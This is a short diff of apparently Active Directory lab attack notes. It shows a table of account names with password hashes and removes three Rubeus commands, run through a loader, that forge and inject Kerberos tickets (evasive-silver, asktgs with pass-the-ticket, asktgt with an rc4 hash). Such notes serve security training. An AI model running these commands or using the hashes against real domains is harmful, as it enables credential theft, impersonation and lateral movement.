@@ -36,14 +36,3 @@
 | 1110    | puretech    | 29ab86c5c4d2aab957763e5c1720486d |
 | 1112    | FINANCE$    | 837402eafa59aa1cc1155ed08f112df3 |
 
-```
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:163373571e6c3e09673010fd60accdf0 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
-```
-
-```
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgs /service:cifs/eurocorp-dc.eurocorp.LOCAL /dc:eurocorp-dc.eurocorp.LOCAL /ptt /ticket:doIGPjCCBjqgAwIBBaED...
-```
-
-```
-.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techadmin /rc4:89b328bd1f40c088e1ba7646013a867a /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
-```
